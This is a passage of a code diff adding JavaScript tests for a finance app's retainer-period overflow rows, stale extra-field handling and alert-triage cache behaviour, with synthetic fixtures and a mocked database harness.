-  // 3. pulse_retainer_periods DB failure surfaces loudly instead of returning []
+  // 3. Challenger Bug 1: handleGetRetainerJobs & projectPhase8ModelToTabGrid propagate col 0/1 across overflow rows
+  await h.supabase.from("pulse_job_invoices").insert({
+    id: makeSyntheticUuid(97620),
+    client_id: f.clientId,
+    client_name: f.clientName,
+    job_id: retJobId,
+    retainer_period_id: p1Id,
+    row_offset: 3,
+    slot_index: 0,
+    slot_order: 4,
+    is_placeholder: false,
+    amount: 500,
+    invoice_ref: "OVF-P1",
+    send_date: "15-Dec-26",
+    days_to_pay: 30,
+    status: "Sent",
+    of_which_recharged: 0,
+    cost_month: "",
+    raw_cells: [500, "OVF-P1", "15-Dec-26", 30, "Sent", 0, ""],
+    custom_formulas: {},
+    field_formulas: {},
+    cell_notes: {},
+    field_notes: {},
+  });
+  await h.supabase
+    .from("pulse_retainer_periods")
+    .update({ metadata: { childCols: { "0": "Overflow Co", "1": "Overflow Retainer" } } })
+    .eq("id", p1Id);
+  const { req: retReq, res: retRes } = createMockReqRes({
+    method: "POST",
+    body: { clientSheetId: f.clientSheetId, clientName: f.clientName, bypassCache: true },
+    sessionUser: ADMIN_USER,
+  });
+  retReq._liveSessionUser = ADMIN_USER;
+  await handleGetRetainerJobs(retReq, retRes, null);
+  assert.equal(retRes.statusCode, 200);
+  const retRows = retRes.body?.jobs?.[0]?.rows || [];
+  assert.equal(retRows.length, 4, "All 4 rows (parent + p0 base + p0 overflow + p1) returned without truncation");
+  const ovf4Row = retRows.find((r) => r.invoiceSlots?.some((s) => s.ref === "OVF-4"));
+  const p1Row = retRows.find((r) => r.invoiceSlots?.some((s) => s.ref === "OVF-P1"));
+  assert.equal(ovf4Row?.rowNum, 4);
+  assert.equal(ovf4Row?.retainerPeriodId, p0Id);
+  assert.equal(p1Row?.rowNum, 5);
+  assert.equal(p1Row?.retainerPeriodId, p1Id);
+
+  const bundleAfterOvf = await preloadClientRelationalJobsBundle(f.clientName, { includeConfirmed: true, includePipeline: false });
+  const projGrid = projectPhase8ModelToTabGrid({
+    tabName: "Confirmed",
+    jobs: h.supabase.__getRows("pulse_jobs"),
+    invoicesByJobId: bundleAfterOvf.invoicesByJobId,
+    expensesByJobId: bundleAfterOvf.expensesByJobId,
+    retainerPeriodsByJobId: bundleAfterOvf.retainerPeriodsByJobId,
+    seriesById: bundleAfterOvf.relLookup.seriesById,
+  });
+  assert.equal(projGrid.valuesGrid[3]?.[0], "Overflow Co", "Overflow row col A propagated in projectPhase8ModelToTabGrid");
+  assert.equal(projGrid.valuesGrid[3]?.[1], "Overflow Retainer", "Overflow row col B propagated in projectPhase8ModelToTabGrid");
+
+  // 4. pulse_retainer_periods DB failure surfaces loudly instead of returning []
   h.supabase.__failNext({
     table: "pulse_retainer_periods",
     op: "select",
@@ -1458,4 +2053,543 @@ test("Cat17.12: M1 latent fixes — pulse_retainer_periods overflow row_offset &
     /pulse_retainer_periods read failed/
   );
   assert.equal(h.rawSheets.__calls.length, 0, "Cat17.12 must make 0 Google Sheets API calls");
+
+  // 5. Challenger Bug 1 (Iter 2): 3-period Fixed Retainer with stale pre-overflow extra_fields ("2:*", "3:*")
+  clearAllCaches();
+  const fStale = makeWave6bPureRelFixture({ includeJobs: false });
+  const staleJobId = makeSyntheticUuid(97650);
+  const staleSerId = makeSyntheticUuid(97651);
+  const sp0Id = makeSyntheticUuid(97652);
+  const sp1Id = makeSyntheticUuid(97653);
+  const sp2Id = makeSyntheticUuid(97654);
+  fStale.tables.pulse_retainer_series = [
+    {
+      id: staleSerId,
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      tab_type: "confirmed",
+      series_type: "fixed",
+      series_key: "fr::stale-ovf",
+      customer_name: "Ovf NoChild Co",
+      series_name: "Ovf NoChild Ret",
+    },
+  ];
+  fStale.tables.pulse_jobs = [
+    {
+      id: staleJobId,
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      tab_type: "confirmed",
+      retainer_series_id: staleSerId,
+      sort_order: 1,
+      sheet_row_num: 2,
+      sheet_child_row_count: 3,
+      customer_name: "Ovf NoChild Co",
+      job_name: "Ovf NoChild Ret",
+      project_code: "OVF-STALE",
+      revenue: 3000,
+      vat_applicable: "Yes",
+      job_type: "Retainer",
+      start_date: "1-Nov-26",
+      end_date: "31-Jan-27",
+      raw_scalars: {},
+      custom_formulas: {},
+      extra_fields: {
+        "2:0": "Stale Co",
+        "2:32": 9999,
+        "3:0": "Stale P2 Co",
+        "3:1": "Stale P2 Ret",
+        "3:32": 8888,
+        "3:37": "01-Feb-25",
+      },
+      cell_notes: {},
+      field_formulas: {},
+      field_notes: {},
+    },
+  ];
+  fStale.tables.pulse_retainer_periods = [
+    {
+      id: sp0Id,
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      tab_type: "confirmed",
+      retainer_series_id: staleSerId,
+      job_id: staleJobId,
+      period_index: 0,
+      period_ym: "2026-11",
+      customer_name: "Ovf NoChild Co",
+      job_name: "Ovf NoChild Ret",
+      metadata: {},
+    },
+    {
+      id: sp1Id,
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      tab_type: "confirmed",
+      retainer_series_id: staleSerId,
+      job_id: staleJobId,
+      period_index: 1,
+      period_ym: "2026-12",
+      customer_name: "Ovf NoChild Co",
+      job_name: "Ovf NoChild Ret",
+      metadata: {},
+    },
+    {
+      id: sp2Id,
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      tab_type: "confirmed",
+      retainer_series_id: staleSerId,
+      job_id: staleJobId,
+      period_index: 2,
+      period_ym: "2027-01",
+      customer_name: "Ovf NoChild Co",
+      job_name: "Ovf NoChild Ret",
+      metadata: {},
+    },
+  ];
+  fStale.tables.pulse_job_invoices = [
+    ...[0, 1, 2, 3].map((idx) => ({
+      id: makeSyntheticUuid(97660 + idx),
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      job_id: staleJobId,
+      retainer_period_id: sp0Id,
+      row_offset: idx < 3 ? 1 : 2,
+      slot_index: idx % 3,
+      slot_order: idx,
+      is_placeholder: false,
+      amount: 250,
+      invoice_ref: `NC-0-${idx + 1}`,
+      send_date: "15-Nov-26",
+      days_to_pay: 30,
+      status: "Sent",
+      of_which_recharged: 0,
+      cost_month: "",
+      raw_cells: [250, `NC-0-${idx + 1}`, "15-Nov-26", 30, "Sent", 0, ""],
+      custom_formulas: {},
+      field_formulas: {},
+      cell_notes: {},
+      field_notes: {},
+    })),
+    {
+      id: makeSyntheticUuid(97665),
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      job_id: staleJobId,
+      retainer_period_id: sp1Id,
+      row_offset: 3,
+      slot_index: 0,
+      slot_order: 4,
+      is_placeholder: false,
+      amount: 1000,
+      invoice_ref: "NC-P1-1",
+      send_date: "15-Dec-26",
+      days_to_pay: 30,
+      status: "Sent",
+      of_which_recharged: 0,
+      cost_month: "",
+      raw_cells: [1000, "NC-P1-1", "15-Dec-26", 30, "Sent", 0, ""],
+      custom_formulas: {},
+      field_formulas: {},
+      cell_notes: {},
+      field_notes: {},
+    },
+    {
+      id: makeSyntheticUuid(97666),
+      client_id: fStale.clientId,
+      client_name: fStale.clientName,
+      job_id: staleJobId,
+      retainer_period_id: sp2Id,
+      row_offset: 4,
+      slot_index: 0,
+      slot_order: 5,
+      is_placeholder: false,
+      amount: 1000,
+      invoice_ref: "NC-P2-1",
+      send_date: "15-Jan-27",
+      days_to_pay: 30,
+      status: "Sent",
+      of_which_recharged: 0,
+      cost_month: "",
+      raw_cells: [1000, "NC-P2-1", "15-Jan-27", 30, "Sent", 0, ""],
+      custom_formulas: {},
+      field_formulas: {},
+      cell_notes: {},
+      field_notes: {},
+    },
+  ];
+  const hStale = makeStrictHarness(fStale);
+
+  // 5A. Without childCols: handleGetRetainerJobs returns all 5 rows (parent + p0 + p0 ovf + p1 + p2)
+  const { req: staleReq, res: staleRes } = createMockReqRes({
+    method: "POST",
+    body: { clientSheetId: fStale.clientSheetId, clientName: fStale.clientName, bypassCache: true },
+    sessionUser: ADMIN_USER,
+  });
+  staleReq._liveSessionUser = ADMIN_USER;
+  await handleGetRetainerJobs(staleReq, staleRes, null);
+  assert.equal(staleRes.statusCode, 200);
+  const staleRows = staleRes.body?.jobs?.[0]?.rows || [];
+  assert.equal(staleRows.length, 5, "All 5 rows returned despite stale extra_fields on shifted offsets");
+  const sp1Row = staleRows.find((r) => r.invoiceSlots?.some((s) => s.ref === "NC-P1-1"));
+  const sp2Row = staleRows.find((r) => r.invoiceSlots?.some((s) => s.ref === "NC-P2-1"));
+  assert.equal(sp1Row?.rowNum, 5);
+  assert.equal(sp1Row?.retainerPeriodId, sp1Id);
+  assert.equal(sp2Row?.rowNum, 6);
+  assert.equal(sp2Row?.retainerPeriodId, sp2Id);
+
+  // 5B. With p1.metadata.childCols: projectPhase8ModelToTabGrid overrides stale extra_fields["3:*"]
+  await hStale.supabase
+    .from("pulse_retainer_periods")
+    .update({ metadata: { childCols: { "0": "Ovf Co", "1": "Ovf Ret" } } })
+    .eq("id", sp1Id);
+  const staleBundle = await preloadClientRelationalJobsBundle(fStale.clientName, { includeConfirmed: true, includePipeline: false });
+  const projStaleGrid = projectPhase8ModelToTabGrid({
+    tabName: "Confirmed",
+    jobs: hStale.supabase.__getRows("pulse_jobs"),
+    invoicesByJobId: staleBundle.invoicesByJobId,
+    expensesByJobId: staleBundle.expensesByJobId,
+    retainerPeriodsByJobId: staleBundle.retainerPeriodsByJobId,
+    seriesById: staleBundle.relLookup.seriesById,
+  });
+  assert.equal(projStaleGrid.valuesGrid[4]?.[0], "Ovf Co", "p1 childCols[0] overrides stale extra_fields['3:0']");
+  assert.equal(projStaleGrid.valuesGrid[4]?.[1], "Ovf Ret", "p1 childCols[1] overrides stale extra_fields['3:1']");
+  assert.equal(projStaleGrid.valuesGrid[4]?.[32] ?? "", "", "Stale extra_fields['3:32'] cleared on shifted p1 offset");
+  assert.equal(projStaleGrid.valuesGrid[4]?.[37] ?? "", "", "Stale extra_fields['3:37'] cleared on shifted p1 offset");
+  assert.equal(hStale.rawSheets.__calls.length, 0, "Cat17.12 stale-extra_fields probe must make 0 Google Sheets API calls");
+});
+
+test("Cat17.13: triageAnalyzerService pure_relational cache-hit (scanLiveExpenseMatchesForAppId_, unpinned jobRowsData) & fallthrough zero-Sheets parity", async () => {
+  const f = makeWave6bPureRelFixture({ includeJobs: false });
+  const unpJobId = makeSyntheticUuid(97701);
+  const confJobId = makeSyntheticUuid(97702);
+  const pipeJobId = makeSyntheticUuid(97703);
+
+  f.tables.pulse_jobs = [
+    {
+      id: unpJobId,
+      client_id: f.clientId,
+      client_name: f.clientName,
+      tab_type: "confirmed",
+      sort_order: 1,
+      sheet_row_num: null,
+      sheet_child_row_count: 0,
+      customer_name: "Unpinned Display Co",
+      job_name: "Unpinned Display Job",
+      project_code: "UNP-JRD",
+      revenue: 2200,
+      direct_costs: 0,
+      vat_applicable: "Yes",
+      job_type: "Project",
+      start_date: "10-Nov-26",
+      end_date: "30-Nov-26",
+      raw_scalars: {},
+      custom_formulas: {},
+      extra_fields: {},
+      cell_notes: {},
+      field_formulas: {},
+      field_notes: {},
+    },
+    {
+      id: confJobId,
+      client_id: f.clientId,
+      client_name: f.clientName,
+      tab_type: "confirmed",
+      sort_order: 2,
+      sheet_row_num: 3,
+      sheet_child_row_count: 0,
+      customer_name: "Expense Slot Co",
+      job_name: "Expense Slot Job",
+      project_code: "EXP-CONF",
+      revenue: 5000,
+      direct_costs: 1000,
+      vat_applicable: "Yes",
+      job_type: "Project",
+      start_date: "10-Nov-26",
+      end_date: "30-Nov-26",
+      raw_scalars: {},
+      custom_formulas: {},
+      extra_fields: {},
+      cell_notes: {},
+      field_formulas: {},
+      field_notes: {},
+    },
+    {
+      id: pipeJobId,
+      client_id: f.clientId,
+      client_name: f.clientName,
+      tab_type: "pipeline",
+      sort_order: 1,
+      sheet_row_num: null,
+      sheet_child_row_count: 0,
+      customer_name: "Missing Match Co",
+      job_name: "Pipeline Fallback Job",
+      project_code: "PIPE-FB",
+      revenue: 1800,
+      direct_costs: 400,
+      vat_applicable: "Yes",
+      job_type: "Project",
+      start_date: "15-Nov-26",
+      end_date: "30-Nov-26",
+      likelihood_pct: 0.7,
+      copied_to_confirmed: "No",
+      raw_scalars: {},
+      custom_formulas: {},
+      extra_fields: {},
+      cell_notes: {},
+      field_formulas: {},
+      field_notes: {},
+    },
+  ];
+  f.tables.pulse_job_expenses = [
+    {
+      id: makeSyntheticUuid(97704),
+      client_id: f.clientId,
+      client_name: f.clientName,
+      job_id: confJobId,
+      row_offset: 0,
+      slot_index: 0,
+      slot_order: 0,
+      is_placeholder: false,
+      description: "Cloud Dev",
+      amount: 200,
+      vat_applicable: "Yes",
+      received_date: "10-Nov-26",
+      days_to_pay: 30,
+      status: "Paid",
+      external_app_id: "EXP-TX-99",
+      raw_cells: ["Cloud Dev", 200, "Yes", "10-Nov-26", 30, "Paid", "EXP-TX-99"],
+      custom_formulas: {},
+      field_formulas: {},
+      cell_notes: {},
+      field_notes: {},
+    },
+  ];
+  f.tables.pulse_outgoing_items = [
+    {
+      id: makeSyntheticUuid(97705),
+      client_id: f.clientId,
+      client_name: f.clientName,
+      section: "contractor",
+      sort_order: 1,
+      sheet_row_num: 13,
+      name: "Duplicate Contractor",
+      vat_applicable: "Yes",
+      invoice_timing: "Curr",
+      payment_timing: "Curr",
+      delivery_pct: 0,
+      is_hidden: false,
+      raw_scalars: { 0: "Duplicate Contractor", 1: "Yes" },
+      monthly_amounts: { 6: 200 },
+      monthly_ym_amounts: { "2025-04": 200 },
+      custom_formulas: {},
+      cell_notes: { 6: "{App ID: EXP-TX-99}{Amt: 200}{Status: Paid}{Rec date: 10-Nov-26}{Pay date: 12-Nov-26}{Description: Cloud Dev}" },
+      field_formulas: {},
+      field_notes: { "2025-04": "{App ID: EXP-TX-99}{Amt: 200}{Status: Paid}{Rec date: 10-Nov-26}{Pay date: 12-Nov-26}{Description: Cloud Dev}" },
+    },
+  ];
+  f.tables.pulse_nb_to_find = [
+    {
+      client_id: f.clientId,
+      client_name: f.clientName,
+      salaries_header_row: [],
+      outgoings_header_row: ["Contractor", "VAT", "Inv", "Pay", "Del%", "Total", "Apr 25"],
+      nb_rows: [],
+      budget_rows: [],
+      outgoings_rollups: {},
+    },
+  ];
+
+  // 1. Cache-hit expenseDashboardDiscr with isDuplicateExpense: true (Bug 2)
+  const expDupAlert = {
+    type: "expense",
+    sheetName: "DirComp",
+    flagType: "expenseDashboardDiscr",
+    alertType: "expenseDashboardDiscr",
+    rowNumber: 6,
+    clientId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    isDuplicateExpense: true,
+    data: {
+      flags: ["0", "1", "0", "0", "0", "0", "0", "0"],
+      confirmed: ["EXP-TX-99", "Expense Slot Co", "Expense Slot Job", "Duplicate Contractor"],
+      accounting: ["10-Nov-26", "Cloud Dev", "200", "", "", "Paid", "EXP-TX-99", "12-Nov-26", "40"],
+    },
+    summary: { transactionId: "EXP-TX-99", amount: 200, vatAmount: 40 },
+  };
+  const expDupFp = buildAlertFingerprint(expDupAlert);
+
+  // 2. Cache-hit unpinned existing_job with jobRow: null & jobUuid (rebuilds jobRowsData)
+  const unpCachedAlert = {
+    type: "crm",
+    sheetName: "CRMComp",
+    alertType: "crmPipeAppDiscr",
+    rowNumber: 7,
+    clientId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    jobUuid: unpJobId,
+    data: {
+      crmData: ["Unpinned Display Co", "Unpinned Display Job", "UNP-JRD"],
+      sheetData: ["UNP-JRD", "Unpinned Display Co", "Unpinned Display Job"],
+    },
+  };
+  const unpFp = buildAlertFingerprint(unpCachedAlert);
+
+  // 3. Cache-hit fallthrough (needsPipelineFallbackCheck) for missing invoice & missing expense without sharedData
+  const missInvAlert = {
+    type: "invoice",
+    sheetName: "InvComp",
+    flagType: "invoiceDashboardDiscr",
+    rowNumber: 8,
+    clientId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    data: {
+      flags: ["1", "0", "0", "0", "0", "0", "0"],
+      accounting: ["Missing Match Co", "Pipeline Fallback Job", "2160", "1800", "360", "INV-MISS-9", "15-Nov-26", "", "", "Sent"],
+      confirmed: [],
+    },
+    summary: {
+      client: "Missing Match Co",
+      job: "Pipeline Fallback Job",
+      amount: 1800,
+      invoiceNo: "INV-MISS-9",
+      sentDate: "15-Nov-26",
+      status: "Sent",
+    },
+  };
+  const missInvFp = buildAlertFingerprint(missInvAlert);
+
+  const missExpAlert = {
+    type: "expense",
+    sheetName: "DirComp",
+    flagType: "expenseDashboardDiscr",
+    rowNumber: 9,
+    clientId: f.clientSheetId,
+    masterSheetId: f.masterSheetId,
+    clientName: f.clientName,
+    data: {
+      flags: ["1", "0", "0", "0", "0", "0", "0", "0"],
+      accounting: ["15-Nov-26", "Pipeline Fallback Cost", "400", "", "400 - Advertising", "Paid", "EXP-MISS-9", "15-Nov-26", "0"],
+      confirmed: [],
+    },
+    summary: {
+      amount: 400,
+      reference: "EXP-MISS-9",
+      description: "Pipeline Fallback Cost",
+      date: "15-Nov-26",
+      accountName: "400 - Advertising",
+      status: "Paid",
+    },
+  };
+  const missExpFp = buildAlertFingerprint(missExpAlert);
+
+  f.tables.alert_memory = [
+    {
+      id: makeSyntheticUuid(97710),
+      fingerprint_hash: expDupFp,
+      alert_type: "expense",
+      client_name: f.clientName,
+      alert_summary: "Dup Expense",
+      cached_options_json: JSON.stringify([
+        { optionId: 1, title: "Ignore duplicate", actionButtonText: "Ignore discrepancy", matchType: "ignore" },
+      ]),
+      status: "cached",
+      data_snapshot: "{}",
+    },
+    {
+      id: makeSyntheticUuid(97711),
+      fingerprint_hash: unpFp,
+      alert_type: "crm",
+      client_name: f.clientName,
+      alert_summary: "Unpinned Job Cache",
+      cached_options_json: JSON.stringify([
+        {
+          optionId: 1,
+          title: "Update job",
+          actionButtonText: "Update Pulse",
+          matchType: "existing_job",
+          jobRow: null,
+          jobUuid: unpJobId,
+          tabName: "Confirmed",
+        },
+      ]),
+      status: "cached",
+      data_snapshot: "{}",
+    },
+    {
+      id: makeSyntheticUuid(97712),
+      fingerprint_hash: missInvFp,
+      alert_type: "invoice",
+      client_name: f.clientName,
+      alert_summary: "Missing Inv Fallthrough",
+      cached_options_json: JSON.stringify([]),
+      status: "cached",
+      data_snapshot: "{}", // missing pipelineChecked -> needsPipelineFallbackCheck
+    },
+    {
+      id: makeSyntheticUuid(97713),
+      fingerprint_hash: missExpFp,
+      alert_type: "expense",
+      client_name: f.clientName,
+      alert_summary: "Missing Exp Fallthrough",
+      cached_options_json: JSON.stringify([]),
+      status: "cached",
+      data_snapshot: "{}", // missing pipelineChecked -> needsPipelineFallbackCheck
+    },
+  ];
+  const h = makeStrictHarness(f);
+
+  // Assert 1: Cache-hit scanLiveExpenseMatchesForAppId_ returns 2 items cleanly
+  const { req: req1, res: res1 } = createMockReqRes({
+    method: "POST",
+    body: { alert: expDupAlert, automationCommanderSheetId: "ac-sheet" },
+    sessionUser: ADMIN_USER,
+  });
+  await handleAnalyzeAlert(req1, res1, null);
+  assert.equal(res1.statusCode, 200);
+  assert.equal(res1.body?.fromCache, true);
+  assert.equal(res1.body?.updatedAlertPatch?.isDuplicateExpense, true);
+  assert.equal(res1.body?.updatedAlertPatch?.expenseSpreadsheetItems?.length, 2);
+
+  // Assert 2: Cache-hit unpinned existing_job rebuilds jobRowsData via jobUuid
+  const { req: req2, res: res2 } = createMockReqRes({
+    method: "POST",
+    body: { alert: unpCachedAlert, automationCommanderSheetId: "ac-sheet" },
+    sessionUser: ADMIN_USER,
+  });
+  await handleAnalyzeAlert(req2, res2, null);
+  assert.equal(res2.statusCode, 200);
+  assert.equal(res2.body?.fromCache, true);
+  assert.ok(Array.isArray(res2.body?.options?.[0]?.jobRowsData) && res2.body.options[0].jobRowsData.length >= 1);
+  assert.equal(res2.body.options[0].jobRowsData[0].jobName, "Unpinned Display Job");
+
+  // Assert 3: Cache-hit fallthrough for missing invoice without sharedData
+  const { req: req3, res: res3 } = createMockReqRes({
+    method: "POST",
+    body: { alert: missInvAlert, automationCommanderSheetId: "ac-sheet" },
+    sessionUser: ADMIN_USER,
+  });
+  await handleAnalyzeAlert(req3, res3, null);
+  assert.equal(res3.statusCode, 200);
+  assert.equal(res3.body?.success, true);
+  assert.notEqual(res3.body?.fromCache, true);
+  assert.ok(res3.body?.options?.some((o) => o.matchType === "pipeline_info"), "Missing invoice fallthrough found Pipeline job");
+
+  // Assert 4: Cache-hit fallthrough for missing expense without sharedData
+  const { req: req4, res: res4 } = createMockReqRes({
+    method: "POST",
+    body: { alert: missExpAlert, automationCommanderSheetId: "ac-sheet" },
+    sessionUser: ADMIN_USER,
+  });
+  await handleAnalyzeAlert(req4, res4, null);
+  assert.equal(res4.statusCode, 200);
+  assert.equal(res4.body?.success, true);
+  assert.notEqual(res4.body?.fromCache, true);
+  assert.ok(res4.body?.options?.some((o) => o.matchType === "pipeline_info"), "Missing expense fallthrough found Pipeline job");
+
+  assert.equal(h.rawSheets.__calls.length, 0, "Cat17.13 must make 0 Google Sheets API calls");
 });
